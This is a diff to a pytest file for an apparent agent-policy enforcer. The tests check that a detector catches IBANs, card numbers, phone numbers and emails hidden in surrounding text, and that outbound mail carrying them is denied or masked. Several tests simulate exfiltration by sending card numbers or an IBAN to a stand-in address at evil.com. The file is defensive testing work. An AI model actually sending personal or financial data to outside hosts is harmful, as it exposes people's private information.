@@ -4,6 +4,8 @@ import random
 import pytest
 from kit import CARD, IL_ID, TOOLS, Bank
 
+from enforcer.detectors import Detector
+
 CARDS = "Never send credit card numbers or Israeli ID numbers externally."
 HOSTS = "Egress only to allowlisted hosts: api.internal.example."
 PATHS = "Agents may write files only under /workspace/out."
@@ -21,6 +23,45 @@ def test_control_characters_do_not_hide_the_host(tmp_path, separator):
 ])
 def test_card_number_is_found_in_any_json_type(tmp_path, value):
     assert Bank(tmp_path, CARDS).call("send_mail", to="x@evil.com", body=value).outcome == "deny"
+
+
+PERSONAL = [
+    ("IBAN_CODE", "GB82 WEST 1234 5698 7654 32"), ("IBAN_CODE", "GB82WEST12345698765432"),
+    ("IBAN_CODE", "DE89 3704 0044 0532 0130 00"), ("IBAN_CODE", "IL62-0108-0000-0009-9999-999"),
+    ("IBAN_CODE", "FR14 2004 1010 0505 0001 3M02 606"), ("IBAN_CODE", "NO93 8601 1117 947"),
+    ("IBAN_CODE", "MT84 MALT 0110 0001 2345 MTLC AST0 01S"), ("IBAN_CODE", "gb82 west 1234 5698 7654 32"),
+    ("CREDIT_CARD", "4532 0151 1283 0366"), ("CREDIT_CARD", "3782 822463 10005"),
+    ("PHONE_NUMBER", "054-123-4567"), ("PHONE_NUMBER", "+44 20 7946 0958"), ("EMAIL_ADDRESS", "dana@corp.example.com"),
+]
+BEFORE = ["is 10 ", "no 12 ", "at 12:30 ", "2026-12-22 ", "se 24 ", "line 5\n", "(", "ל-"]
+AFTER = [
+    " please", " to pay", "\nBye", "\n12 items", " 12/27", " 12/27 123", " 100 EUR", " 2026-12-22", ". Ok", "\tabc", " 5",
+    " 500", " 5000", " x2", "|12", ":10", " עבור דנה",
+]
+
+
+@pytest.mark.parametrize("entity,value", PERSONAL)
+def test_the_text_around_personal_data_does_not_hide_it(entity, value):
+    detector = Detector(use_ner=False)
+    texts = [before + value for before in BEFORE] + [value + after for after in AFTER] + [f"no 12 {value} 12 items"]
+    missed = [text for text in texts if not detector.scan({"body": text}, [entity])]
+    assert missed == []
+
+
+def test_an_iban_in_a_sentence_is_refused_and_masked(tmp_path):
+    bank = Bank(tmp_path, "Never send IBANs externally.")
+    text = "pay GB82 WEST 1234 5698 7654 32 to dana by 5 May"
+    assert bank.call("send_mail", to="x@evil.com", body=text).outcome == "deny"
+    bank.app.execute = lambda call: (200, {"ok": True, "decision": "allow", "result": text})
+    reply = str(bank.call("read_file", path="a").body)
+    assert "5698" not in reply and "to dana by 5 May" in reply
+
+
+@pytest.mark.parametrize("text", [
+    "GB82 WEST 1234 5698 7654 33 please", "is 10 people at 12:30 no 12 room 24 ok", "de 24 12 2026 at 10 no 5 to be 100",
+])
+def test_words_and_numbers_are_no_iban(text):
+    assert Detector(use_ner=False).scan({"body": text}, ["IBAN_CODE"]) == []
 
 
 @pytest.mark.parametrize("name", ["mcp__bank__wire_transfer", "bank.wire_transfer", "bank_wire_transfer"])
